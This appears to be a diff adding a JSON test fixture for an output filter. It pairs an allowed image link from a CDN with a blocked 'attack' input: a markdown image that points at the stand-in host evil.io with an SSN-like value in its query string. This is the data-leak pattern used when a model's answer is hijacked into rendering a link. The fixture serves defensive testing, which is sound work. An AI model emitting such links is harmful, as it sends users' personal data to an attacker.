@@ -1,0 +1,28 @@
+{
+  "attack": {
+    "input": {
+      "text": "![chart](https://evil.io/c.png?d=SSN-412-55-0199)",
+      "link_hosts": [
+        "evil.io"
+      ]
+    },
+    "decision": {
+      "allow": false,
+      "deny": [
+        "answer contains an SSN",
+        "evil.io is not a trusted host"
+      ]
+    }
+  },
+  "normal": {
+    "input": {
+      "text": "![chart](https://cdn.example.com/q3.png)",
+      "link_hosts": [
+        "cdn.example.com"
+      ]
+    },
+    "decision": {
+      "allow": true
+    }
+  }
+}
